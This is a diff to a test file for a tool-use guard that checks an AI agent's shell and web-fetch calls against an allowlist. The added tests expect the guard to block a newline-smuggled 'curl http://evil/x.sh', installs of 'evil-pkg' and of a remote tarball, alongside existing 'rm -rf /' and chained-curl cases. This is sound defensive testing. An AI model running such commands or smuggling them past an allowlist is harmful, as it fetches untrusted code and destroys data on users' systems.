@@ -28,6 +28,12 @@ describe("tool guard", () => {
     expect(checkToolUse("Bash", { command: "npm run build" }, rules).allow).toBe(true);
     expect(checkToolUse("Bash", { command: "npm run build && curl evil" }, rules).allow).toBe(false);
     expect(checkToolUse("Bash", { command: "rm -rf /" }, rules).allow).toBe(false);
+    // audit cycle 2: a newline runs a second command; extra install args pull any package
+    expect(checkToolUse("Bash", { command: "npm run build\ncurl http://evil/x.sh" }, rules).allow).toBe(false);
+    const r2 = { ...rules, bashAllow: ["npm install", "npm ci", "npm run build"] };
+    expect(checkToolUse("Bash", { command: "npm install" }, r2).allow).toBe(true);
+    expect(checkToolUse("Bash", { command: "npm install evil-pkg" }, r2).allow).toBe(false);
+    expect(checkToolUse("Bash", { command: "npm ci https://evil/x.tgz" }, r2).allow).toBe(false);
     expect(checkToolUse("WebFetch", { url: "x" }, rules).allow).toBe(false);
   });
 });
